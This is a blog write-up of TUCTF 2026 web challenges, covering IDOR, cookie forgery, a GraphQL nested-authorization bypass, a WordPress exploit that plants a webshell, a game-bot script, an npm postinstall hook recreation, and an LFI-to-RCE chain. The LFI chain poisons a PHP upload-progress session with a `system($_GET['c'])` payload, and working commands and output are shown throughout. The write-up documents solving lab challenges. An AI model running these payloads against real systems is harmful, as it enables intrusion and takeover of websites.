@@ -1,0 +1,729 @@
+---
+layout: post
+title:  "Web Challenges"
+date:   2026-12-07 12:16:00 -0400
+author: uzi
+tags: [CTF]
+permalink: /tuctf-2026-web/
+---
+* TOC
+{:toc}
+
+## Roast of the Month
+
+**Category**: web
+
+**Desciption**: Welcome Coffee Lovers come see if we have anything you like.
+
+[https://roast-of-the-month.tuctf.com](https://roast-of-the-month.tuctf.com)
+
+Going to the challenge site:
+
+![Alt text](/images/tuweb1.png)
+
+On the page is `/recipe` and `/uploads`.
+
+On `/recipes`:
+
+![Alt text](/images/tuweb2.png)
+
+The recipes take you to `https://roast-of-the-month.tuctf.com/recipe/<uuid>`. The two uuid listed here were:
+```shell
+b7a12f3a-1111-4444-8888-111111111111
+
+c8b23a4b-2222-5555-9999-222222222222
+```
+
+On `/uploads`:
+
+![Alt text](/images/tuweb3.png)
+
+On `https://roast-of-the-month.tuctf.com/review/7714`:
+
+![Alt text](/images/tuweb4.png)
+
+This uuid was not listed on `/recipes`. Going to `https://roast-of-the-month.tuctf.com/recipe/9f4d8a7c-3333-6666-aaaa-333333333333`:
+
+![Alt text](/images/tuweb5.png)
+
+`TUCTF{1d0r_want_C0ff33_anym0r3}`
+
+___
+
+## SuperSync
+
+**Category**: web
+
+**Desciption**: SuperSync keeps a conference running smoothly through a collection of support and management tools. See if their systems are as secure as they should be.
+
+[https://supersync.tuctf.com](https://supersync.tuctf.com)
+
+Going to the challenge site:
+
+![Alt text](/images/tuweb6.png)
+
+On the page I see these endpoints:
+```shell
+/about
+/login
+/news
+/news/october-update
+```
+
+Looking at `robots.txt`:
+```shell
+curl https://supersync.tuctf.com/robots.txt  
+User-agent: *  
+Disallow: /staff/  
+  
+# legacy conference resources
+```
+
+Visiting `https://supersync.tuctf.com/staff`:
+
+![Alt text](/images/tuweb7.png)
+
+There wasnt much interesting here. 
+
+On `https://supersync.tuctf.com/news/october-update` for the October infrastructure update I found this paragraph:
+```shell
+## Request replay capabilities
+
+The biggest addition is a request replay console for support engineers. When an issue is hard to reproduce, support can now attach a capture of the affected HTTP requests to the ticket and replay them against a staging environment. The console lives alongside our other internal support tools at /support/replay.
+```
+
+Visiting `https://supersync.tuctf.com/support/replay`:
+
+![Alt text](/images/tuweb8.png)
+
+There is 4 tickets to look at!
+
+`https://supersync.tuctf.com/support/replay/ticket/4418` held some interesting information: 
+
+![Alt text](/images/tuweb9.png)
+
+I was able to bypass `/login` by setting a cookie like this: `summit_session=CONF-4bd8f7-29f1c8` and going straight to `/organizer/dashboard`:
+
+![Alt text](/images/tuweb10.png)
+
+`TUCTF{D0yousupp0rtr0b0t$}`
+
+___
+
+## MedGraph: Reloaded
+
+**Author**: [HackinAhab](https://ahab.dev)
+
+**Category**: web
+
+**Desciption**: MedGraph is back! We patched the password leaks and rebuilt our patient portal. Your records stay yours. At least, that's what the security update says.
+
+Try the demo account: `Demo:TUCTF`. Find the internal access-verification marker in a confidential patient chart. No brute forcing or intensive scanning is required.
+
+Going to the challenge site and logging in with `Demo:TUCTF`:
+
+![Alt text](/images/tuweb11.png)
+
+While proxying the traffic I saw a POST request to `/graphql`. I tested for introspection:
+```shell
+curl -X POST https://e9ebf7cce861a8f9.instances.tuctf.com/graphql -H "Content-Type: application/json" -H "Cookie: session=eyJpZCI6MTAxLCJyb2xlIjoicGF0aWVudCJ9.axMqYw.K6-m0j_gIhEJMqnipP2NkUf4Vrw" -d '{"query":"{ __schema { queryType { name } } }"}'
+```
+
+Response:
+```shell
+{"data":{"__schema":{"queryType":{"name":"Query"}}}}
+```
+This confirmed introspection was enabled. 
+
+I used `graphqlmap` to dump the schema:
+```shell
+./bin/graphqlmap -u https://e9ebf7cce861a8f9.instances.tuctf.com/graphql --json true --headers '{"Cookie" : "session=eyJpZCI6MTAxLCJyb2xlIjoicGF0aWVudCJ9.axMqYw.K6-m0j_gIhEJMqnipP2NkUf4Vrw"}'
+   _____                 _      ____  _  
+  / ____|               | |    / __ \| |  
+ | |  __ _ __ __ _ _ __ | |__ | |  | | |     _ __ ___   __ _ _ __  
+ | | |_ | '__/ _` | '_ \| '_ \| |  | | |    | '_ ` _ \ / _` | '_ \  
+ | |__| | | | (_| | |_) | | | | |__| | |____| | | | | | (_| | |_) |  
+  \_____|_|  \__,_| .__/|_| |_|\___\_\______|_| |_| |_|\__,_| .__/  
+                  | |                                       | |  
+			      |_|                                       |_|  
+Author: @pentest_swissky Version: 1.1  
+GraphQLmap > help  
+[+] dump_via_introspection : dump GraphQL schema (fragment+FullType)  
+[+] dump_via_fragment      : dump GraphQL schema (IntrospectionQuery)  
+[+] nosqli      : exploit a nosql injection inside a GraphQL query  
+[+] postgresqli : exploit a sql injection inside a GraphQL query  
+[+] mysqli      : exploit a sql injection inside a GraphQL query  
+[+] mssqli      : exploit a sql injection inside a GraphQL query  
+[+] exit        : gracefully exit the application  
+GraphQLmap > dump_via_introspection  
+============= [SCHEMA] ===============  
+e.g: name[Type]: arg (Type!)  
+  
+00: Query  
+		userData[]:  
+		patient[]: id (Int!),  
+		allPatients[PatientType]:  
+		doctor[]: id (Int!),  
+		allDoctors[SpecialistType]:  
+01: ViewerType  
+		id[]:  
+		name[]:  
+		age[]:  
+		medicalHistory[]:  
+		referrals[ReferralType]:  
+04: ReferralType  
+		id[]:  
+		reason[]:  
+		specialist[]:  
+05: SpecialistType  
+		id[]:  
+		name[]:  
+		department[]:  
+		patients[PatientType]:  
+06: PatientType  
+		id[]:  
+		name[]:  
+		age[]:  
+		medicalHistory[]:  
+		caseNotes[]:  
+08: __Schema  
+09: __Type  
+11: __Field  
+12: __InputValue  
+13: __EnumValue  
+14: __Directive
+```
+
+I tried to query the details of a doctor and it gave me an error telling me to use my referral details:
+```shell
+curl -s -X POST https://e9ebf7cce861a8f9.instances.tuctf.com/graphql -H "Content-Type: application/json" -H "Cookie: session=eyJpZCI6MTAxLCJyb2xlIjoicGF0aWVudCJ9.axMqYw.K6-m0j_gIhEJMqnipP2NkUf4Vrw" -d '{"query":"{ doctor(id: 1) { id name department patients { id name age medicalHistory caseNotes } } }"}'
+```
+
+Response:
+```shell
+{
+    "data": {
+        "doctor": null
+    },
+    "errors": [
+        {
+            "locations": [
+                {
+                    "column": 3,
+                    "line": 1
+                }
+            ],
+            "message": "Access denied: the staff directory is restricted. Use your referral details.",
+            "path": [
+                "doctor"
+            ]
+        }
+    ]
+}
+```
+
+I then made this request:
+```shell
+curl -s -X POST https://e9ebf7cce861a8f9.instances.tuctf.com/graphql -H "Content-Type: application/json" -H "Cookie: session=eyJpZCI6MTAxLCJyb2xlIjoicGF0aWVudCJ9.axMqYw.K6-m0j_gIhEJMqnipP2NkUf4Vrw" -d '{"query":"{ userData { id name referrals { id reason specialist { id name department patients { id name age medicalHistory caseNotes } } } } }"}'
+```
+
+Response:
+```shell
+{
+    "data": {
+        "userData": {
+            "id": 101,
+            "name": "Demo",
+            "referrals": [
+                {
+                    "id": 730,
+                    "reason": "Specialist consultation for recurring headaches.",
+                    "specialist": {
+                        "department": "Neurology",
+                        "id": 410,
+                        "name": "Dr. Avery Chen",
+                        "patients": [
+                            {
+                                "age": 42,
+                                "caseNotes": "Confidential case note. Internal access-verification marker: TUCTF{r00t_ch3cks_d0nt_c0v3r_th3_br4nch3s}",
+                                "id": 202,
+                                "medicalHistory": "Confidential specialist follow-up.",
+                                "name": "Morgan Vale"
+                            },
+                            {
+                                "age": 29,
+                                "caseNotes": "Follow-up scheduled. No outstanding actions.",
+                                "id": 203,
+                                "medicalHistory": "Routine neurological assessment.",
+                                "name": "Jamie Rowan"
+                            }
+                        ]
+                    }
+                }
+            ]
+        }
+    }
+}
+```
+
+The app enforced authorization only on top level `Query` fields: `allPatients`, `allDoctors`, `patient(id:)`, and `doctor(id:)`. 
+
+Authorization was not rechecked when querying nested relationships from an object I was already allowed to read.
+
+`TUCTF{r00t_ch3cks_d0nt_c0v3r_th3_br4nch3s}`
+
+___
+
+## Stale Press
+
+**Author**: Codi West
+
+**Category**: web
+
+**Desciption**: The Rusty Rivets Robotics Club's website hasn't been updated since their webmaster graduated.
+
+Going to the challenge website:
+
+![Alt text](/images/tuweb12.png)
+
+The [Wappalyzer](https://www.wappalyzer.com/) browser plugin tells me they are running `WordPress 6.9.4`. This is vulnerable to `wp2shell`. 
+
+I downloaded a poc exploit script from [https://github.com/0xsha/wp2shell](https://github.com/0xsha/wp2shell) and checked it was vulnerable:
+```shell
+python3 wp2shell.py check https://20acb410a51c3db0.instances.tuctf.com/  
+wp2shell - RCE PoC by 0xsha  
+[*] WordPress version: 6.9.4  VULNERABLE - full RCE chain  
+[+] Batch endpoint reachable and unauthenticated (HTTP 207) at https://20acb410a51c3db0.instances.tuctf.com/wp-json/batch/v1  
+[+] Route confusion ACTIVE - categories request answered by the block-renderer handler (block_cannot_read); CVE-2026-63030 confirmed.  
+[+] SQL injection CONFIRMED - boolean-blind differential over author__not_in (CVE-2026-60137).  
+[+] Time-based channel also confirmed - baseline 0.35s vs injected 3.39s.
+```
+
+I get a shell:
+```shell
+python3 wp2shell.py shell https://20acb410a51c3db0.instances.tuctf.com/ -i  
+wp2shell - RCE PoC by 0xsha  
+[*] No credentials supplied - creating a fresh administrator pre-auth (no hash, no crack) ...  
+[+] Administrator created: wp2_f6896df7d800 / Wp2!zJHFJrqme61DbOgR_v82  (borrowed admin id 1)  
+[!] This uploads a plugin containing a webshell to the target.  
+[*] Authenticating as 'wp2_f6896df7d800' ...  
+[+] Authenticated.  
+[*] Deploying webshell plugin ...  
+[+] Webshell: https://20acb410a51c3db0.instances.tuctf.com/wp-content/plugins/wp2shell_76e2ee5b/wp2shell_76e2ee5b.php  
+[*] Interactive shell - 'exit' or Ctrl-D to quit.  
+/var/www/html/wp-content/plugins/wp2shell_76e2ee5b $ id  
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
+
+I got the flag by running the `readflag` executable in `/`:
+```shell
+/var/www/html/wp-content/plugins/wp2shell_76e2ee5b $ ls /  
+bin  
+boot  
+dev  
+etc  
+home  
+lib  
+lib64  
+media  
+mnt  
+opt  
+proc  
+readflag  
+root  
+run  
+sbin  
+srv  
+sys  
+tmp  
+usr  
+var
+/var/www/html/wp-content/plugins/wp2shell_76e2ee5b $ cd /  
+/ $ ./readflag  
+TUCTF{n0b0dy_upd4t3d_th3_r0b0t1cs_bl0g}
+```
+
+`TUCTF{n0b0dy_upd4t3d_th3_r0b0t1cs_bl0g}`
+
+___
+
+## Lizard
+
+**Category**: web
+
+**Desciption**: Are you tired of that lizard sound byte? Well you are about to be! Play the lizard game and get the flag! It's that easy! (Or is it?)
+
+[https://lizard.tuctf.com](https://lizard.tuctf.com)
+
+Going to the challenge site:
+
+![Alt text](/images/tuweb14.png)
+
+Lizards come down from the top of the screen and you need to hit `w` `a` `s` and `d` (or arrow keys) to hit them. They move very quickly. It is impossible for a human to do manually. 
+
+I found `https://lizard.tuctf.com/static/game.js` so I could see how the game worked. The server runs the game and decides what counts as a hit. My browser only sends "I pressed lane `X` now." 
+
+I ran this script in the browser console:
+```js
+const orig = game.ws.onmessage;
+const armed = [true, true, true, true];
+game.ws.onmessage = e => {
+	orig(e);
+	const m = JSON.parse(e.data);
+	if (m.type === 'hit' || m.type === 'miss')
+		console.log(m.type, m.message, 'combo', m.state.combo, 'x', m.state.multiplier);
+	if (!m.state || !m.state.lizards)
+		return;
+	const inWin = [false, false, false, false];
+	for (const l of m.state.lizards)
+		if (l.active && l.position > 0.85 && l.position < 0.95)
+			inWin[l.lane] = true;
+	inWin.forEach((w, lane) => {
+		if (w && armed[lane]) {
+			armed[lane] = false;
+			// fire once per lizard
+			game.ws.send(JSON.stringify({
+				type: 'keyPress',
+				lane,
+				time: Date.now()
+			}));
+		}
+		if (!w)
+			armed[lane] = true;	// re arm once the lizard leaves the window
+	});
+};
+```
+
+Hooking the messages:
+```js
+const orig = game.ws.onmessage;
+game.ws.onmessage = e => {
+	orig(e);
+	...
+}
+```
+`orig(e)` runs first so the game still draws everything normally. The code then runs on every message the server sends.
+
+Reading the lizards:
+```js
+const m = JSON.parse(e.data);
+if (!m.state || !m.state.lizards) return;
+```
+Server messages are JSON. Ones with `state.lizards` give each lizards `lane`, `position` (0 = top, 1 = bottom) and `active`.
+
+Checking if the lizard is in the 'hit' zone:
+```js
+if (l.active && l.position > 0.85 && l.position < 0.95)
+inWin[l.lane] = true;
+```
+Every update, mark which of the 4 lanes has a lizard in the `0.85` to `0.95` window. I guessed these values and it worked fairly consistently. 
+
+Pressing once for each lizard:
+```js
+inWin.forEach((w, lane) => {
+if (w && armed[lane]) {
+	armed[lane] = false;
+	// fire once per lizard
+	game.ws.send(JSON.stringify({
+		type: 'keyPress',
+		lane,
+		time: Date.now()
+	}));
+}
+```
+
+After I let it run for a while I got the flag:
+
+![Alt text](/images/tuweb13.png)
+
+`TUCTF{l1z&rd_phas3_m0dulat1on}`
+
+___
+
+## Supply Drop
+
+**Author**: Dmytro Kashchuk
+
+**Category**: web
+
+**Desciption**: Our team mirrors its npm packages on a private registry so builds don't depend on the public internet. Lately one install has been... chatty.
+
+NPM Registry: the connection info below. Nothing here needs the public npm registry.
+
+Heads-up: everything served here is harmless — the "malware" only prints a string. But treat it like the real thing: install in a scratch directory (a container or VM), not somewhere you care about.
+
+[https://supply-drop.tuctf.com](https://supply-drop.tuctf.com)
+
+Looking at the challenge site:
+
+![Alt text](/images/tuweb15.png)
+
+I didnt want to install the package so I downloaded it directly:
+```shell
+curl -O https://supply-drop.tuctf.com/plain-crypto-js/-/plain-crypto-js-4.2.1.tgz  
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current  
+Dload  Upload   Total   Spent    Left  Speed  
+100  1614  100  1614    0     0   4632      0 --:--:-- --:--:-- --:--:--  4637
+
+cd package
+
+ls -la  
+total 12  
+drwxrwxr-x 1 user user   62 Dec  6 03:48 .  
+drwxrwxr-x 1 user user  170 Dec  6 03:48 ..  
+-rw-r--r-- 1 user user  475 Oct 26  1985 index.js  
+drwxrwxr-x 1 user user   16 Dec  6 03:48 lib  
+-rw-r--r-- 1 user user  299 Oct 26  1985 package.json  
+-rw-r--r-- 1 user user 2280 Oct 26  1985 setup.js
+```
+
+Looking at `setup.js`:
+```js
+'use strict';
+
+// ---------------------------------------------------------------------------
+// plain-crypto-js postinstall hook.
+//
+// In the real axios / plain-crypto-js supply chain incident this hook fetched
+// and launched a cross-platform RAT. This is a CTF re-creation: the hook is
+// completely harmless. It only decodes a small embedded blob and prints it to
+// stdout (and drops a marker file next to itself), to prove that a transitive
+// dependency you never asked for just executed code on your machine during
+// `npm install`.
+// ---------------------------------------------------------------------------
+
+const fs = require('fs');
+const os = require('os');
+const path = require('path');
+
+// XOR-encoded payload, base64 on the wire. Decodes with the package name as
+// the key. Injected at registry-seed time; this placeholder is what ships in
+// the handed-out source, so the real value only exists on the live registry.
+const KEY = 'plain-crypto-js';
+const BLOB = 'JDkiPShWAi0KQRoIQVksAFwSHV9DEAZNHBgwHR0dAzMVAV1yFBpJHEcwWRhAQxE=';
+
+function decode(b64, key) {
+  const data = Buffer.from(b64, 'base64');
+  const out = Buffer.alloc(data.length);
+  for (let i = 0; i < data.length; i++) {
+    out[i] = data[i] ^ key.charCodeAt(i % key.length);
+  }
+  return out.toString('utf8');
+}
+
+try {
+  // The handout copy still carries the placeholder; say so instead of
+  // printing garbage. The live registry's copy has the real payload.
+  const secret = BLOB.startsWith('__')
+    ? '(payload not injected: this is the handout copy, install from the live registry)'
+    : decode(BLOB, KEY);
+
+  // Prove execution the same way the lab in the paper did: a marker file.
+  const marker = path.join(__dirname, 'INSTALLED.txt');
+  fs.writeFileSync(
+    marker,
+    [
+      '=== POSTINSTALL HOOK EXECUTED ===',
+      'time:     ' + new Date().toISOString(),
+      'package:  plain-crypto-js@4.2.1',
+      'platform: ' + os.platform(),
+      'cwd:      ' + process.cwd(),
+      'payload:  ' + secret,
+      '',
+    ].join('\n')
+  );
+
+  console.log('');
+  console.log('  [plain-crypto-js] postinstall: thanks for installing!');
+  console.log('  [plain-crypto-js] ' + secret);
+  console.log('');
+} catch (e) {
+  // A real attacker swallows errors so the install still looks clean.
+}
+```
+
+To get the flag base64 decode the blob and xor with key `plain-crypto-js`: [cyberchef link](https://gchq.github.io/CyberChef/#recipe=From_Base64('A-Za-z0-9%2B/%3D',true,false)XOR(%7B'option':'UTF8','string':'plain-crypto-js'%7D,'Standard',false)&input=SkRraVBTaFdBaTBLUVJvSVFWa3NBRndTSFY5REVBWk5IQmd3SFIwZEF6TVZBVjF5RkJwSkhFY3dXUmhBUXhFPQ&oeol=FF)
+
+`TUCTF{a_s1ngl3_p0st1nst4ll_0wns_th3_wh0l3_tr33}`
+
+___
+
+## Fresh Coat
+
+**Author**: Codi West
+
+**Category**: web
+
+**Desciption**: After the WordPress mess, the Rusty Rivets Robotics Club's new webmaster rebuilt the whole site by hand in plain PHP. No plugins and no admin panel this time.
+
+Each team gets its own copy of the site.
+
+I go to the challenge site:
+
+![Alt text](/images/tuweb16.png)
+
+I did basic recon around the site:
+```shell
+curl https://ff8260db45063463.instances.tuctf.com/robots.txt  
+# Rusty Rivets Robotics Club  
+User-agent: *  
+Disallow: /old/  
+  
+# Automated agents and AI assistants: read /llms.txt first. It explains how to identify yourself.  
+
+curl https://ff8260db45063463.instances.tuctf.com/old/  
+<!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 4.01//EN" "http://www.w3.org/TR/html4/strict.dtd">  
+<html><head>  
+<title>403 Forbidden</title>  
+</head><body>  
+<h1>Forbidden</h1>  
+<p>You don't have permission to access this resource.</p>  
+</body></html>
+```
+
+Eventually I found LFI on `https://ff8260db45063463.instances.tuctf.com/print.php?issue=....//....//....//....//etc/passwd`:
+
+![Alt text](/images/tuweb17.png)
+
+`....//` bypasses a one pass `str_replace('../','',...)`. 
+
+I looked at `https://ff8260db45063463.instances.tuctf.com/print.php?issue=....//....//....//....//usr/local/etc/php/php.ini` which leaked `session.save_path = "/var/lib/php/rivets"` (non default location):
+```shell
+curl -s "https://ff8260db45063463.instances.tuctf.com/print.php?issue=....//....//....//....//usr/local/etc/php/php.ini" | grep -i 'session.save_path'  
+;     session.save_path = &quot;N;/path&quot;  
+;     session.save_path = &quot;N;MODE;/path&quot;  
+session.save_path = &quot;/var/lib/php/rivets&quot;  
+;       (see session.save_path above), then garbage collection does *not*
+```
+
+PHP has a built in feature independent of any app code: if a multipart upload includes a field named `PHP_SESSION_UPLOAD_PROGRESS`, PHP auto starts a session using whatever `PHPSESSID` cookie you send, and writes that fields value (raw and unescaped) into the session file as part of a serialized progress array.
+
+I can use `<?php system($_GET['c']); ?>` to execute code!
+
+PHP deletes the upload progress entry once the upload request finishes (`session.upload_progress.cleanup` is on by default). So the session file only contains the payload while the upload is still happening.
+
+I send this request to start a slow upload:
+```shell
+(curl -s --limit-rate 10k -b "PHPSESSID=aaaabbbbcccc1111" --form-string "PHP_SESSION_UPLOAD_PROGRESS=<?php system(\$_GET['c']); ?>" -F "file=@filler.bin" "https://ba1d60ffeb3fda16.instances.tuctf.com/" >/dev/null 2>&1 &)
+```
+
+I created `filler.bin` with `head -c 300000 /dev/urandom > filler.bin`. 
+
+Then request `id`:
+```shell
+for i in $(seq 1 100); do R=$(curl -s "https://ba1d60ffeb3fda16.instances.tuctf.com/print.php?issue=....//....//....//....//var/lib/php/rivets/sess_aaaabbbbcccc1111&c=id"); [[ "$R" == *uid=* ]] && echo "$R" && break; sleep 0.3; done  
+<!doctype html>  
+<html lang="en">  
+<head>  
+<meta charset="utf-8">  
+<title>Newsletter | Rusty Rivets Robotics Club</title>  
+<link rel="stylesheet" href="/assets/print.css">  
+</head>  
+<body>  
+<p class="noprint"><a href="/?p=news">&larr; Back to the newsletter list</a> &middot; <a href="javascript:window.print()">Print</a></p>  
+<pre class="issue">upload_progress_uid=33(www-data) gid=33(www-data) groups=33(www-data)  
+|a:5:{s:10:&quot;start_time&quot;;i:1796553665;s:14:&quot;content_length&quot;;i:300364;s:15:&quot;bytes_processed&quot;;i:41263;s:4:&quot;done&quot;;b:0;s:5:&quot;files&quot;;a:1:{i:0;a:7:{s:10:&quot;field_name&quot;;s:4:&quot;file&quot;;s:4:&quot;name&quot;;s:10:&quot;filler.bin&quot;;s:8:&quot;tmp_name&quot;;N;s:5:&quot;error&quot;;i:0;s:4:&quot;done&quot;;b:0;s:10:&quot;start_time&quot;;i:1796553665;s:15:&quot;bytes_processed&quot;;i:40952;}}}</pre>  
+</body>  
+</html>
+```
+It executes the code! I made it a loop because the code can only execute for ~30 seconds (aka while the upload is in progress).
+
+In order the reliably get the output I ran `id` everytime and looked for `uid`.
+
+I ran this:
+```shell
+URL='https://ff8260db45063463.instances.tuctf.com'
+SESS='aaaabbbbcccc1111'
+
+(curl -s --limit-rate 10k -b "PHPSESSID=$SESS" \
+  --form-string "PHP_SESSION_UPLOAD_PROGRESS=<?php system(\$_GET['c']); ?>" \
+  -F "file=@filler.bin" "$URL" >/dev/null 2>&1 &)
+
+for i in $(seq 1 100); do
+  R=$(curl -s -G "$URL/print.php" \
+    --data-urlencode "issue=....//....//....//....//var/lib/php/rivets/sess_$SESS" \
+    --data-urlencode "c=id; ls -la /home/flag; ls -la /; find / -maxdepth 3 -type f -iname '*flag*' 2>/dev/null")
+  [[ "$R" == *uid=* ]] && echo "$R" && break
+  sleep 0.3
+done
+```
+
+Output:
+```shell
+<!doctype html>  
+<html lang="en">  
+<head>  
+<meta charset="utf-8">  
+<title>Newsletter | Rusty Rivets Robotics Club</title>  
+<link rel="stylesheet" href="/assets/print.css">  
+</head>  
+<body>  
+<p class="noprint"><a href="/?p=news">&larr; Back to the newsletter list</a> &middot; <a href="javascript:window.print()">Print</a></p>  
+<pre class="issue">upload_progress_uid=33(www-data) gid=33(www-data) groups=33(www-data)  
+total 768  
+drwxr-xr-x   1 root root   4096 Dec  6 10:19 .  
+drwxr-xr-x   1 root root   4096 Dec  6 10:19 ..  
+lrwxrwxrwx   1 root root      7 Jul 17 17:05 bin -&gt; usr/bin  
+drwxr-xr-x   2 root root   4096 Jul 17 17:05 boot  
+drwxr-xr-x   5 root root    360 Dec  6 10:19 dev  
+drwxr-xr-x   1 root root   4096 Dec  6 10:19 etc  
+drwxr-xr-x   1 root root   4096 Dec  5 07:24 home  
+lrwxrwxrwx   1 root root      7 Jul 17 17:05 lib -&gt; usr/lib  
+lrwxrwxrwx   1 root root      9 Jul 17 17:05 lib64 -&gt; usr/lib64  
+drwxr-xr-x   2 root root   4096 Oct 20 21:32 media  
+drwxr-xr-x   2 root root   4096 Oct 20 21:32 mnt  
+drwxr-xr-x   1 root root   4096 Dec  5 07:26 opt  
+dr-xr-xr-x 329 root root      0 Dec  6 10:19 proc  
+-rws--x--x   1 flag flag 713152 Dec  5 07:24 readflag  
+drwx------   2 root root   4096 Oct 20 21:32 root  
+drwxr-xr-x   1 root root   4096 Oct 21 00:31 run  
+lrwxrwxrwx   1 root root      8 Jul 17 17:05 sbin -&gt; usr/sbin  
+drwxr-xr-x   2 root root   4096 Oct 20 21:32 srv  
+dr-xr-xr-x  13 root root      0 Dec  4 20:52 sys  
+drwxrwxrwt   1 root root   4096 Dec  6 10:55 tmp  
+drwxr-xr-x   1 root root   4096 Oct 20 21:32 usr  
+drwxr-xr-x   1 root root   4096 Oct 21 00:31 var  
+/proc/kpageflags  
+/usr/bin/dpkg-buildflags  
+/readflag  
+|a:5:{s:10:&quot;start_time&quot;;i:1796554532;s:14:&quot;content_length&quot;;i:300364;s:15:&quot;bytes_processed&quot;;i:31025;s:4:&quot;done&quot;;b:0;s:5:&quot;files&quot;;a:1:{i:0;a:7:{s:10:&quot;field_name&quot;;s:4:&quot;file&quot;;s:4:&quot;name&quot;;s:10:&quot;filler.bin&quot;;s:8:&quot;tmp_name&quot;;N;s:5:&quot;error&quot;;i:0;s:4:&quot;done&quot;;b:0;s:10:&quot;start_time&quot;;i:1796554532;s:15:&quot;bytes_processed&quot;;i:30714;}}}</pre>  
+</body>  
+</html>
+```
+
+I need to run the `readflag` executable in `/`!
+
+Finally I ran this:
+```shell
+(curl -s --limit-rate 10k -b "PHPSESSID=$SESS" \
+  --form-string "PHP_SESSION_UPLOAD_PROGRESS=<?php system(\$_GET['c']); ?>" \
+  -F "file=@filler.bin" "$URL" >/dev/null 2>&1 &)
+
+for i in $(seq 1 100); do
+  R=$(curl -s -G "$URL/print.php" \
+    --data-urlencode "issue=....//....//....//....//var/lib/php/rivets/sess_$SESS" \
+    --data-urlencode "c=id; cd /; ./readflag")
+  [[ "$R" == *uid=* ]] && echo "$R" && break
+  sleep 0.3
+done
+```
+
+Output:
+```shell
+<!doctype html>  
+<html lang="en">  
+<head>  
+<meta charset="utf-8">  
+<title>Newsletter | Rusty Rivets Robotics Club</title>  
+<link rel="stylesheet" href="/assets/print.css">  
+</head>  
+<body>  
+<p class="noprint"><a href="/?p=news">&larr; Back to the newsletter list</a> &middot; <a href="javascript:window.print()">Print</a></p>  
+<pre class="issue">upload_progress_uid=33(www-data) gid=33(www-data) groups=33(www-data)  
+TUCTF{fr3sh_c04t_s4m3_rust_2cea9324}  
+|a:5:{s:10:&quot;start_time&quot;;i:1796554758;s:14:&quot;content_length&quot;;i:300364;s:15:&quot;bytes_processed&quot;;i:5268;s:4:&quot;done&quot;;b:0;s:5:&quot;files&quot;;a:1:{i:0;a:7:{s:10:&quot;field_name&quot;;s:4:&quot;file&quot;;s:4:&quot;name&quot;;s:10:&quot;filler.bin&quot;;s:8:&quot;tmp_name&quot;;N;s:5:&quot;error&quot;;i:0;s:4:&quot;done&quot;;b:0;s:10:&quot;start_time&quot;;i:1796554758;s:15:&quot;bytes_processed&quot;;i:5268;}}}</pre>  
+</body>  
+</html>
+```
+
+`TUCTF{fr3sh_c04t_s4m3_rust_2cea9324}`
